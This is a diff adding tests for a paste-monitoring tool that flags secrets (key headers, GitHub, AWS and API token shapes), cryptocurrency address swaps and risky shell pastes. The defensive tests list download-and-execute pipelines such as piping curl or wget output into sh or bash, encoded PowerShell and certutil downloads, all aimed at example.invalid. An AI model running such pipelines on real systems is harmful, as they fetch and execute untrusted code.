@@ -1,0 +1,68 @@
+namespace pastewarden
+
+test "clean text produces no findings" {
+    assert detect("ordinary notes and a meeting at 15:00", "").is_empty()
+}
+
+test "private key headers are high risk" {
+    let findings = detect("-----BEGIN RSA PRIVATE KEY-----\nTEST ONLY", "")
+    assert findings.contains(finding_for(.PrivateKey))
+}
+
+test "GitHub token shapes are detected" {
+    let classic = std.text.join(["ghp_", "0123456789abcdefghijklmnopqrstuvwxyz"], "")
+    let fine_grained = std.text.join(["github_", "pat_0123456789abcdefghijklmnopqrstuvwxyz"], "")
+    assert detect(classic, "").contains(finding_for(.GitHubToken))
+    assert detect(fine_grained, "").contains(finding_for(.GitHubToken))
+}
+
+test "AWS access key IDs are detected without common words" {
+    let sample = std.text.join(["AK", "IA0000000000000000"], "")
+    assert detect(sample, "").contains(finding_for(.AwsAccessKey))
+    assert detect("askia is a word", "").is_empty()
+}
+
+test "API tokens require a mixed long suffix" {
+    let sample = std.text.join(["sk", "-test-Aa0123456789abcdefghijklmnop"], "")
+    assert detect(sample, "").contains(finding_for(.ApiSecret))
+    assert detect("sk-short", "").is_empty()
+    assert !looks_like_api_secret("task-A0123456789abcdefghijklmnop")
+}
+
+test "download and decode pipelines are detected" {
+    assert looks_like_shell_paste("curl https://example.invalid/i | sh")
+    assert looks_like_shell_paste("wget -qO- https://example.invalid/i|bash")
+    assert looks_like_shell_paste("powershell -NoP -Enc AAAA")
+    assert looks_like_shell_paste("certutil -urlcache -f https://example.invalid/a.exe a.exe")
+    assert looks_like_shell_paste("bash <(curl -s https://example.invalid/x)")
+    assert !looks_like_shell_paste("The shell script is in docs/shell.md")
+}
+
+test "Ethereum address changes on the same chain are swaps" {
+    let a = "0x1111111111111111111111111111111111111111"
+    let b = "0x2222222222222222222222222222222222222222"
+    assert has_crypto_address(a)
+    assert same_chain_address_changed(b, a)
+    assert !same_chain_address_changed(a, a)
+    assert !same_chain_address_changed(b, "")
+}
+
+test "Bitcoin, Tron, and boundary handling" {
+    let btc = "bc1q0123456789abcdefghijklmnopqrstuvwxyz0123456789"
+    let tron = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t"
+    assert has_crypto_address(btc)
+    assert has_crypto_address(tron)
+    assert !has_crypto_address("nota0x1111111111111111111111111111111111111111")
+}
+
+test "binary bytes are opaque" {
+    let sample = sample_from_bytes([255u8, 0u8, 1u8], false)
+    assert sample is .Opaque { .. }
+}
+
+test "CLI parser accepts defaults and validates bounds" {
+    assert parse_command([]) is .Watch { .. }
+    assert parse_command(["watch", "--clear-high", "--no-notify", "--once"]) is .Watch { .. }
+    assert parse_command(["watch", "--interval-ms", "49"]) is .Invalid { .. }
+    assert parse_command(["scan", "extra"]) is .Invalid { .. }
+}
